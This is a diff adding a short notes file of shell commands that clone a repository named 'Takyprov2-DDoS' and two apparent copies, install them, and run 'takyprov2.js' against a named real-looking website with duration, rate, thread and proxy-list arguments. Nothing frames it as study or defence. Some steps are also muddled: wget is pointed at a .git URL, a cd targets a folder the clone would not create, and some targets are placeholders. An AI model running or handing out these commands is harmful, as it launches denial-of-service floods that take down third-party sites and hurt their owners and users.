@@ -1,0 +1,28 @@
+git clone https://github.com/bayhackplis1/Takyprov2-DDoS
+
+cd Takyprov2-DDoS
+
+npm install
+
+node takyprov2.js
+
+node takyprov2.js https://www.pyrmontwm.com/?web_id=AGENCUAN 9999 100 5 mix.txt
+node takyprov2.js https://www.pyrmontwm.com/ 9999 100 5 proxy.txt
+node takyprov2.js sss 9999 100 5 proxy.txt
+
+git clone https://github.com/berto420-hub/tersangka.git
+wget https://github.com/berto420-hub/tersangka.git
+cd tersangka
+npm install
+
+node takyprov2.js
+======================================================================================
+git clone https://github.com/merci88official/gelek.git
+
+cd Takyprov2-DDoS
+
+npm install
+
+node takyprov2.js
+
+node takyprov2.js ss 9999 100 5 proxy.txt
